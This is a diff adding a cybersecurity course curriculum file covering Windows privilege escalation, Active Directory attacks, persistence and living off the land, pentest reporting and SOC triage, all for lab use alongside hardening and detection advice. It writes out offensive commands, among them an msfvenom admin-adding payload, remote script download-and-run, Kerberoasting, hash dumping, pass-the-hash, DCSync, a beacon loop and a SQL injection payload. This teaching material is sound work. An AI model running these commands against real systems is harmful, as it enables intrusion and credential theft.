@@ -1,0 +1,492 @@
+- day: 56
+  title: Windows Privilege Escalation
+  hook: From a normal user to SYSTEM. Learn the Windows misconfigurations attackers hunt for — services, tokens, stored credentials and AlwaysInstallElevated — and how to close them.
+  level: Intermediate
+  time: 120 min
+  lab: Windows 10/11 lab VM with deliberate misconfigurations
+  goals:
+    - Enumerate a Windows host for privilege escalation paths
+    - Exploit weak service permissions and unquoted service paths
+    - Explain token privileges like SeImpersonatePrivilege
+    - Find stored credentials and AlwaysInstallElevated
+    - Harden Windows against each technique
+  why:
+    - Ransomware needs admin | Encrypting a whole machine and disabling defenses requires high privileges.
+    - Service accounts are risky | Web and database service accounts often hold impersonation privileges.
+    - Same checklist for defenders | Every escalation path maps to a hardening control.
+  concepts:
+    - type: table
+      eyebrow: Checklist
+      title: Windows privilege escalation checks
+      head: [Check, Command, Look for]
+      widths: [2.8, 5.0, 4.33]
+      rows:
+        - Privileges | whoami /priv | SeImpersonate, SeBackup, SeDebug
+        - Services | sc qc NAME / accesschk -uwcqv | Writable service binaries or configs
+        - Unquoted paths | wmic service get name,pathname | C:\Program Files\My App\svc.exe without quotes
+        - Installer policy | reg query HKLM\...\Installer | AlwaysInstallElevated = 1 in HKLM and HKCU
+        - Stored credentials | cmdkey /list | Saved credentials usable with runas
+        - Files | findstr /si password *.xml *.ini *.txt | Unattend.xml, scripts, configs
+    - type: cards
+      eyebrow: Techniques
+      title: Common Windows escalation paths
+      cards:
+        - Weak service permissions | Change a service’s binary path to your program, then restart it.
+        - Unquoted service path | Windows tries C:\Program.exe before the real path.
+        - Token impersonation | SeImpersonatePrivilege plus Potato-style exploits reach SYSTEM.
+        - AlwaysInstallElevated | Any MSI installs as SYSTEM.
+        - Stored credentials | Unattend files, saved RDP creds, scripts with passwords.
+        - DLL hijacking | Plant a DLL in a writable folder a privileged program loads from.
+    - type: compare
+      eyebrow: Defense
+      title: Hardening Windows against escalation
+      labels: [Harden, Detect]
+      left:
+        - Quote service paths and lock down service ACLs
+        - Disable AlwaysInstallElevated
+        - Use gMSAs and least-privilege service accounts
+        - Remove local admin rights; deploy LAPS
+      right:
+        - Event 7045 and 4697 — new services
+        - Event 4672 — special privileges at logon
+        - EDR alerts on Potato tools and token manipulation
+        - Sysmon process creation from service accounts
+  labs:
+    - title: Enumerate with built-in tools
+      goal: Run as the low-privilege user in PowerShell.
+      shell: ps
+      code: |
+        whoami /priv
+        Get-CimInstance Win32_Service | Where-Object { $_.PathName -notmatch '^"' -and $_.PathName -match ' ' } | Select-Object Name, PathName
+        reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+        cmdkey /list
+        Get-ChildItem C:\ -Recurse -Include unattend.xml,*.config -ErrorAction SilentlyContinue | Select-String -Pattern "password"
+    - title: Automated enumeration with winPEAS
+      goal: Download winPEAS from the PEASS-ng releases into your lab VM.
+      shell: ps
+      code: |
+        iwr http://10.10.10.4:8000/winPEASx64.exe -OutFile $env:TEMP\wp.exe
+        & $env:TEMP\wp.exe quiet servicesinfo
+        # PowerUp from PowerSploit — classic checks
+        IEX (iwr http://10.10.10.4:8000/PowerUp.ps1 -UseBasicParsing)
+        Invoke-AllChecks
+    - title: Exploit an unquoted service path
+      goal: Your lab service runs C:\Program Files\Lab App\svc.exe without quotes and you can write to C:\Program Files\Lab.
+      code: |
+        # On Kali — build a payload that adds a local admin (lab only)
+        msfvenom -p windows/x64/exec CMD="net localgroup administrators analyst /add" -f exe -o Lab.exe
+        # Copy to C:\Program Files\Lab.exe on the victim, then restart the service
+        | PS> Restart-Service LabApp
+        | PS> net localgroup administrators
+  do:
+    - Enumerate fully before exploiting
+    - Check service ACLs with accesschk
+    - Record exactly which misconfiguration you used
+    - Restore services and remove payloads afterwards
+  avoid:
+    - Crashing production services during testing
+    - Running unknown binaries from the internet
+    - Leaving new admin accounts behind
+    - Ignoring service accounts in hardening
+  cheat:
+    - whoami /priv ~~ Token privileges of the current user
+    - sc qc SERVICE ~~ Service binary path and account
+    - accesschk.exe -uwcqv USER * ~~ Services a user can modify
+    - cmdkey /list ~~ Stored credentials
+    - winPEASx64.exe ~~ Automated enumeration
+    - Invoke-AllChecks ~~ PowerUp privesc checks
+  quiz:
+    - Why is an unquoted service path with spaces exploitable? | Windows tries each space-separated prefix as an executable, so a writable earlier folder lets you plant one.
+    - What does SeImpersonatePrivilege allow? | Impersonating other tokens, which Potato exploits abuse to reach SYSTEM.
+    - What does AlwaysInstallElevated do? | Installs any MSI package with SYSTEM privileges — dangerous when enabled.
+  challenge: Configure three Windows privesc misconfigurations in your lab, exploit each one, then fix them and prove the fix.
+  deliver: Before-and-after evidence for each in days/day-056.
+
+- day: 57
+  title: Active Directory Attacks
+  hook: Remember your Day 30 lab? Today you attack it — Kerberoasting, AS-REP roasting, pass-the-hash and BloodHound attack paths — then learn the detections that stop real attackers.
+  level: Advanced
+  time: 150 min
+  lab: lab.local from Day 30, plus Kali
+  goals:
+    - Enumerate AD with BloodHound and NetExec
+    - Perform Kerberoasting and AS-REP roasting
+    - Explain and demonstrate pass-the-hash
+    - Understand DCSync and Golden Ticket attacks
+    - Map each attack to detection and prevention controls
+  why:
+    - The ransomware highway | Most enterprise ransomware intrusions escalate through Active Directory to Domain Admin.
+    - Any user is enough | A single low-privilege domain account can often reach Domain Admin through misconfigurations.
+    - Detectable | Every attack today leaves events defenders can alert on.
+  concepts:
+    - type: table
+      eyebrow: Attack catalogue
+      title: Common Active Directory attacks
+      head: [Attack, Needs, Result]
+      widths: [3.0, 4.3, 4.83]
+      rows:
+        - Kerberoasting | Any domain user | Crack service account passwords offline
+        - AS-REP roasting | Accounts without pre-authentication | Crack those users’ passwords offline
+        - Pass-the-hash | An NTLM hash | Log in without knowing the password
+        - Password spraying | User list | Valid credentials (Day 43)
+        - DCSync | Replication rights | Every password hash in the domain
+        - Golden Ticket | krbtgt hash | Forge tickets as anyone, for years
+        - ADCS abuse (ESC1–ESC8) | Misconfigured certificate templates | Certificates that authenticate as admins
+    - type: steps
+      eyebrow: Attack path
+      title: A typical path to Domain Admin
+      steps:
+        - Foothold | Phished user on a workstation
+        - Enumerate | BloodHound maps users, groups and sessions
+        - Roast | Kerberoast a service account with a weak password
+        - Move | Use its admin rights to reach a server with a DA session
+        - Dominate | Dump credentials or DCSync as Domain Admin
+    - type: compare
+      eyebrow: Defense
+      title: Prevent and detect AD attacks
+      labels: [Prevent, Detect]
+      left:
+        - gMSAs or 25+ character passwords for service accounts
+        - Require Kerberos pre-authentication
+        - Tiered admin model and Protected Users group
+        - Fix ADCS template misconfigurations
+      right:
+        - Event 4769 with RC4 encryption — Kerberoasting
+        - Event 4768 without pre-auth — AS-REP roasting
+        - Event 4662 replication from non-DCs — DCSync
+        - Honey service accounts nobody should request
+  labs:
+    - title: Enumerate with NetExec and BloodHound
+      goal: From Kali, with alice’s domain credentials.
+      code: |
+        nxc smb 10.10.10.0/24 -u alice -p 'Password1!' --shares
+        nxc ldap 10.10.10.20 -u alice -p 'Password1!' --users
+        # Collect data for BloodHound
+        bloodhound-python -d lab.local -u alice -p 'Password1!' -ns 10.10.10.20 -c All
+        # Import the JSON into BloodHound CE and run Shortest Paths to Domain Admins
+    - title: Kerberoasting and AS-REP roasting
+      goal: Request tickets as a normal user, then crack them offline.
+      code: |
+        impacket-GetUserSPNs lab.local/alice:'Password1!' -dc-ip 10.10.10.20 -request -outputfile kerb.txt
+        hashcat -m 13100 kerb.txt /usr/share/wordlists/rockyou.txt
+        # Users without Kerberos pre-auth
+        impacket-GetNPUsers lab.local/ -usersfile users.txt -dc-ip 10.10.10.20 -format hashcat -outputfile asrep.txt
+        hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt
+    - title: Pass-the-hash and DCSync
+      goal: With a cracked admin account — see how fast the domain falls.
+      code: |
+        # Dump local hashes from a server where svc_sql is admin
+        impacket-secretsdump lab.local/svc_sql:'Summer2027'@10.10.10.30
+        # Pass-the-hash — no password needed
+        nxc smb 10.10.10.30 -u Administrator -H aad3b435b51404eeaad3b435b51404ee:<nthash>
+        # DCSync as a Domain Admin — every hash in the domain
+        impacket-secretsdump lab.local/da_bob:'...'@10.10.10.20 -just-dc-ntlm
+  do:
+    - Run BloodHound against your own domain regularly
+    - Use gMSAs for service accounts
+    - Separate admin accounts by tier
+    - Alert on 4769 RC4 requests and replication from non-DCs
+  avoid:
+    - Domain Admins logging into workstations
+    - Weak passwords on accounts with SPNs
+    - Ignoring ADCS — it is a common path to DA
+    - Running these tools in production without approval
+  cheat:
+    - nxc smb NET -u U -p P ~~ Test creds and list shares across hosts
+    - bloodhound-python -c All ~~ Collect AD data for BloodHound
+    - impacket-GetUserSPNs ... -request ~~ Kerberoast
+    - impacket-GetNPUsers ... ~~ AS-REP roast
+    - impacket-secretsdump ~~ Dump hashes, or DCSync
+    - certipy find -vulnerable ~~ Find vulnerable ADCS templates
+  quiz:
+    - Why can any domain user Kerberoast? | Any user can request a service ticket, which is encrypted with the service account’s password hash.
+    - What makes pass-the-hash possible? | NTLM authentication accepts the hash itself as proof, so the password isn’t needed.
+    - Which event helps detect Kerberoasting? | 4769 service ticket requests, especially with RC4 encryption for many SPNs.
+  challenge: Find and exploit a full path from alice to Domain Admin in your lab, then fix every link and show BloodHound no longer finds a path.
+  deliver: Attack path, BloodHound screenshots and remediation in days/day-057.
+
+- day: 58
+  title: Post-Exploitation, Persistence and Living off the Land
+  hook: Getting in is half the story. Attackers then dig in, blend in and spread out. Learn post-exploitation, persistence and living-off-the-land — and the traces each one leaves.
+  level: Advanced
+  time: 120 min
+  lab: Linux and Windows lab VMs
+  goals:
+    - Explain post-exploitation goals — situational awareness, credentials, movement
+    - Implement and detect common persistence on Linux and Windows
+    - Use living-off-the-land binaries via GTFOBins and LOLBAS
+    - Understand C2 frameworks and beaconing
+    - Map techniques to ATT&CK and detections
+  why:
+    - Dwell time matters | The longer attackers stay hidden, the more damage they do.
+    - Built-in tools evade AV | LOLBins are signed and trusted, so attackers prefer them.
+    - Purple-team value | Practising persistence teaches you exactly what to hunt for.
+  concepts:
+    - type: cards
+      eyebrow: Goals
+      title: What attackers do after getting in
+      cards:
+        - Situational awareness | Who am I, where am I, what can I reach?
+        - Credential access | Dump hashes, tokens, browser and cloud credentials.
+        - Persistence | Survive reboots and password changes.
+        - Lateral movement | PsExec, WMI, WinRM, SSH, RDP.
+        - Collection | Find and stage valuable data.
+        - Exfiltration | Send it out over HTTPS, DNS or cloud storage.
+    - type: table
+      eyebrow: Persistence
+      title: Persistence techniques and their traces
+      head: [Technique, Platform, Detection source]
+      widths: [4.0, 2.2, 5.93]
+      rows:
+        - SSH authorized_keys | Linux | File integrity monitoring on ~/.ssh
+        - Cron job or systemd unit | Linux | auditd and file monitoring (Days 7 and 8)
+        - Run key | Windows | Sysmon event 13
+        - Scheduled task | Windows | Event 4698 and Sysmon 1
+        - New service | Windows | Event 7045
+        - WMI event subscription | Windows | Sysmon events 19, 20 and 21
+        - New local or domain admin | Both | Events 4720 and 4732
+    - type: compare
+      eyebrow: Living off the land
+      title: LOLBins — legitimate tools, malicious use
+      labels: [Windows (LOLBAS), Linux (GTFOBins)]
+      left:
+        - certutil -urlcache downloads files
+        - rundll32 and regsvr32 execute code
+        - mshta runs remote HTA scripts
+        - bitsadmin transfers files in the background
+      right:
+        - curl and wget download payloads
+        - bash /dev/tcp opens reverse shells
+        - openssl encrypts and exfiltrates data
+        - find, vim and awk escape to shells
+  labs:
+    - title: Linux persistence — and finding it
+      goal: Plant two persistence methods, then detect them.
+      code: |
+        # Attacker — SSH key and a systemd user service
+        echo "ssh-ed25519 AAAA...lab-attacker" >> ~/.ssh/authorized_keys
+        mkdir -p ~/.config/systemd/user && cp beacon.service ~/.config/systemd/user/
+        systemctl --user enable --now beacon
+        # Defender — what changed recently?
+        find / -xdev -newermt "-1 hour" -type f \( -path "*/.ssh/*" -o -path "*/systemd/*" \) 2>/dev/null
+        systemctl --user list-unit-files --state=enabled
+    - title: Windows persistence with built-in tools
+      goal: Create a scheduled task and a service, then find both.
+      shell: ps
+      code: |
+        schtasks /create /tn "OneDriveUpdate" /tr "C:\Windows\System32\notepad.exe" /sc onlogon /ru SYSTEM
+        sc.exe create LabSvc binPath= "C:\Windows\System32\notepad.exe" start= auto
+        # Defender view
+        Get-WinEvent -FilterHashtable @{LogName='Security'; Id=4698} -MaxEvents 3
+        Get-WinEvent -FilterHashtable @{LogName='System'; Id=7045} -MaxEvents 3
+        schtasks /delete /tn "OneDriveUpdate" /f; sc.exe delete LabSvc
+    - title: Living off the land and beaconing
+      goal: See how LOLBins and C2 traffic look to a defender.
+      code: |
+        # Windows LOLBin download (lab) — triggers Defender and Sysmon alerts
+        | certutil -urlcache -split -f http://10.10.10.4:8000/test.txt C:\Users\Public\t.txt
+        # Simulated beacon every 30 s with jitter
+        while true; do curl -s http://10.10.10.4:8000/ping > /dev/null; sleep $((25 + RANDOM % 10)); done &
+        # Defender — find regular intervals in connection logs (Zeek, proxy, firewall)
+  do:
+    - Practise persistence so you know where to hunt
+    - Baseline scheduled tasks, services and keys
+    - Monitor LOLBin command lines closely
+    - Clean up every artefact after testing
+  avoid:
+    - Leaving test persistence on any system
+    - Allow-listing tools just because Microsoft signed them
+    - Ignoring user-level persistence
+    - Missing low-and-slow beaconing because volume is small
+  cheat:
+    - schtasks /query /fo LIST /v ~~ All scheduled tasks in detail
+    - Get-CimInstance Win32_StartupCommand ~~ Startup programs
+    - "systemctl list-unit-files --state=enabled ~~ Enabled systemd units"
+    - cat ~/.ssh/authorized_keys ~~ SSH keys that grant access
+    - lolbas-project.github.io ~~ Windows living-off-the-land binaries
+    - gtfobins.github.io ~~ Unix living-off-the-land binaries
+  quiz:
+    - Why do attackers prefer LOLBins? | They are signed, already present and trusted, so they evade many security tools.
+    - Which Windows event shows a scheduled task was created? | 4698.
+    - What is beaconing? | Malware checking in with its C2 server at regular, often jittered, intervals.
+  challenge: Plant five persistence mechanisms across your lab, swap VMs with yourself tomorrow, and find all five using only logs and built-in tools.
+  deliver: A hunt report mapping each finding to ATT&CK in days/day-058.
+
+- day: 59
+  title: Writing a Penetration Test Report
+  hook: The report is the product. Clients never see your terminal — they see your findings. Learn to write reports that executives understand and engineers can act on.
+  level: Intermediate
+  time: 90 min
+  lab: Markdown and a report template
+  goals:
+    - Structure a professional penetration test report
+    - Write an executive summary for non-technical readers
+    - Rate findings consistently with CVSS and business context
+    - Write reproducible steps, evidence and clear fixes
+    - Avoid the most common reporting mistakes
+  why:
+    - It’s what clients pay for | A great hack with a poor report is a poor engagement.
+    - Drives real fixes | Clear, prioritised findings get remediated; vague ones get ignored.
+    - Portfolio proof | Public write-ups and sample reports win interviews.
+  concepts:
+    - type: steps
+      eyebrow: Structure
+      title: Sections of a pentest report
+      steps:
+        - Executive summary | One page — overall risk, key issues, top actions
+        - Scope and method | What was tested, when and how
+        - Findings summary | Table of findings by severity
+        - Detailed findings | One section per issue
+        - Appendices | Tools, raw output, retest results
+    - type: cards
+      eyebrow: One finding
+      title: What every finding needs
+      cards:
+        - Title | Specific — SQL injection in /api/orders search parameter.
+        - Severity | CVSS score plus business context.
+        - Description | What is wrong, in plain language.
+        - Steps to reproduce | Exact requests, payloads and screenshots.
+        - Impact | What an attacker could actually do.
+        - Remediation | Concrete fix and references.
+    - type: compare
+      eyebrow: Writing
+      title: Weak versus strong reporting
+      labels: [Weak, Strong]
+      left:
+        - Scanner output pasted as findings
+        - Everything rated critical
+        - Jargon in the executive summary
+        - Fix — apply best practices
+      right:
+        - Validated issues with proof
+        - Ratings tied to real impact
+        - Business risk in plain language
+        - Fix — use parameterised queries in OrderRepository.search()
+  labs:
+    - title: Set up a report repository
+      goal: Write in Markdown, keep evidence organised and export to PDF.
+      code: |
+        mkdir -p report/{findings,evidence} && cd report
+        cat > findings/F01-sqli.md << 'EOF'
+        | ## F01 — SQL injection in search (High, CVSS 8.6)
+        | **Affected:** http://10.10.10.5/dvwa/vulnerabilities/sqli/  **Parameter:** id
+        | **Steps:** 1. Log in  2. Send id=1' UNION SELECT user,password FROM users-- -
+        | **Impact:** Full read access to user credentials.
+        | **Fix:** Use parameterised queries; restrict the DB account.
+        | EOF
+        pandoc findings/*.md -o pentest-report.pdf
+    - title: Use a reporting tool
+      goal: SysReptor and Ghostwriter are free, self-hosted pentest reporting platforms.
+      code: |
+        # SysReptor community edition
+        curl -sL https://docs.sysreptor.com/install.sh | bash
+        # Calculate a CVSS 4.0 vector consistently
+        | https://www.first.org/cvss/calculator/4.0
+  do:
+    - Write the executive summary last, but read it first
+    - Give every finding reproducible steps
+    - Prioritise by real risk, not tool severity
+    - Have someone else review the report
+  avoid:
+    - Pasting raw scanner output
+    - Leaving client secrets or passwords in screenshots
+    - Blaming individuals in findings
+    - Vague recommendations
+  cheat:
+    - pandoc *.md -o report.pdf ~~ Markdown to PDF
+    - first.org/cvss/calculator/4.0 ~~ CVSS 4.0 calculator
+    - SysReptor / Ghostwriter ~~ Free pentest reporting platforms
+    - Executive summary ~~ Risk, key issues, top 3 actions
+  quiz:
+    - Who is the executive summary for? | Non-technical leaders who need the overall risk and key actions.
+    - Why include steps to reproduce? | So engineers can confirm the issue and verify the fix.
+    - Why shouldn’t you report raw scanner output? | It contains false positives and lacks validated impact and context.
+  challenge: Write a full report for your Metasploitable assessment from Days 53–55 with an executive summary and at least five findings.
+  deliver: The PDF report in days/day-059 — a strong portfolio piece. Phase 5 complete!
+
+- day: 60
+  title: Blue Team and SOC Fundamentals
+  hook: Welcome to Phase 6 — defense. Learn how a Security Operations Centre works, what analysts do on shift, and how alerts become incidents.
+  level: Beginner–Intermediate
+  time: 75 min
+  lab: Browser and the SOC tools you’ll build in the next days
+  goals:
+    - Describe SOC roles — tier 1, tier 2, tier 3, engineers and leads
+    - Follow the alert triage workflow
+    - Explain SOC metrics — MTTD, MTTR and false positive rate
+    - Understand the SOC tool stack — SIEM, EDR, SOAR, ticketing, threat intel
+    - Handle alert fatigue and the role of AI in the 2027 SOC
+  why:
+    - The biggest entry door | SOC analyst is the most common first job in cybersecurity.
+    - Speed limits damage | The faster an intrusion is detected and contained, the smaller the impact.
+    - AI is changing tier 1 | AI assistants now summarise alerts — analysts who can verify and investigate are more valuable.
+  concepts:
+    - type: table
+      eyebrow: Roles
+      title: Who does what in a SOC
+      head: [Role, Responsibilities]
+      widths: [3.2, 8.93]
+      rows:
+        - Tier 1 analyst | Monitor queues, triage alerts, escalate real incidents
+        - Tier 2 analyst | Deep investigation, scoping, containment actions
+        - Tier 3 / threat hunter | Proactive hunting, advanced forensics, malware analysis
+        - Detection engineer | Write and tune detection rules (Day 63)
+        - SOC manager | Metrics, staffing, process and reporting
+    - type: steps
+      eyebrow: Triage
+      title: The alert triage workflow
+      steps:
+        - Receive | Alert arrives in the SIEM or EDR queue
+        - Validate | True positive, false positive or benign?
+        - Enrich | User, host, IP reputation, related events
+        - Scope | How many systems and users are affected?
+        - Decide | Close with notes, or escalate as an incident
+    - type: cards
+      eyebrow: Tool stack
+      title: The modern SOC tool stack
+      cards:
+        - SIEM | Central log search and correlation — Splunk, Sentinel, Elastic, Wazuh.
+        - EDR / XDR | Endpoint telemetry and response — isolate a host in one click.
+        - SOAR | Automated playbooks for enrichment and response (Day 74).
+        - Threat intelligence | Indicator reputation and actor context (Day 73).
+        - Case management | Tickets, evidence and timelines — TheHive, Jira.
+        - AI assistants | Summarise, query and draft — always verify the output.
+  labs:
+    - title: Practise triage on a sample alert
+      goal: Work through this alert as a tier 1 analyst would.
+      shell: none
+      code: |
+        | ALERT  Suspicious PowerShell — encoded command
+        | Host   FIN-LT-042   User  LAB\priya   Time  2027-02-03 10:14 IST
+        | Cmd    powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBi...
+        | Parent winword.exe
+        |
+        | 1. Decode the command    2. Check the parent process    3. Look up the URL and hash
+        | 4. Search for the same command on other hosts    5. Decide — escalate or close?
+    - title: Decode the payload
+      goal: Encoded PowerShell is UTF-16LE base64.
+      code: |
+        echo 'SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA' | base64 -d | iconv -f UTF-16LE -t UTF-8; echo
+        > IEX (New-Object Net.WebClient)
+        # Verdict — Word launching hidden, encoded PowerShell that downloads code = escalate
+  do:
+    - Document every triage decision
+    - Enrich before deciding
+    - Escalate early when unsure
+    - Tune noisy rules instead of ignoring them
+  avoid:
+    - Closing alerts without notes
+    - Trusting AI summaries without checking the raw data
+    - Alert fatigue — silently ignoring a rule that always fires
+    - Containing hosts before preserving evidence when it matters
+  cheat:
+    - MTTD / MTTR ~~ Mean time to detect / respond
+    - True / false positive ~~ Real threat / wrong alert
+    - base64 -d | iconv -f UTF-16LE ~~ Decode PowerShell -enc payloads
+    - CyberChef ~~ Browser tool for decoding anything
+  quiz:
+    - What does a tier 1 SOC analyst mainly do? | Monitor and triage alerts, then escalate real incidents.
+    - What is MTTD? | Mean time to detect — how long threats go unnoticed on average.
+    - Why is Word spawning encoded PowerShell an escalation? | Office rarely launches hidden encoded shells; it typically means a malicious document.
+  challenge: Sign up for a free blue-team platform (LetsDefend, Blue Team Labs Online or TryHackMe SOC Level 1) and triage five alerts.
+  deliver: Triage notes for each alert in days/day-060.
